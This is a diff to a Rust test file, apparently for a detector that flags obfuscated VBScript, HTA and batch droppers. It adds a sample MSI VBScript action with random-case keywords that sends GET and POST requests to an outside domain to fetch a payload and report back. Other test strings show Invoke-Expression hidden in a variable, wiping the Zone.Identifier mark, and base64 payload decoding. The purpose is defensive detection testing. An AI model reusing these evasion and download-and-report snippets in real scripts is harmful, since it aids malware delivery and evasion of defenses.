@@ -1871,6 +1871,10 @@ fn crypter_tricks_in_vbs_hta_bat_are_flagged() {
     assert!(hit("$hulemenneske='iex'; .$hulemenneske ($x)", "Invoke-Expression in a variable"));
     assert!(hit("cfx.Run \"cmd.exe /c type nul > \"\"\" & WScript.ScriptFullName & \":Zone.Identifier\"\" 2>nul\", 0", "downloaded-from-internet mark"));
     assert!(hit("Set d = CreateObject(\"msxml2.DOMDocument.3.0\")\ne.dataType = \"bin.base64\"\nSet s = CreateObject(\"ADODB.Stream\")", "hidden in base64"));
+    // an MSI's inline VBScript action with keywords in random case
+    let msi_vbs = "SET o=CReaTeObjECT(\"WScript.Shell\"):SET Q=createobject(\"MSXML2.XMLHTTP\")\nQ.opEN\"GET\",\"https://\"&H&\"/postback\",FAlse:Q.send\n\
+        q.OpEN\"POST\",\"https://\"&\"lifeofaReBel.COM\"&\"/report\",False\nQ.Open\"GET\",\"https://\"&\"lIfeoFaRebeL.Com\"&\"/d/qvaip8\",FalsE\nq.OpeN\"POST\",x,FaLSe\n";
+    assert!(made(msi_vbs, ".vbs"));
     // hand-written scripts stay quiet
     let admin ="Set fso = CreateObject(\"Scripting.FileSystemObject\")\nExecuteGlobal fso.OpenTextFile(\"lib.vbs\").ReadAll\n\
         Dim strName, objShell, i\nSet objShell = CreateObject(\"WScript.Shell\")\nobjShell.Run \"notepad.exe\", 1\nc = Chr(65)\n";
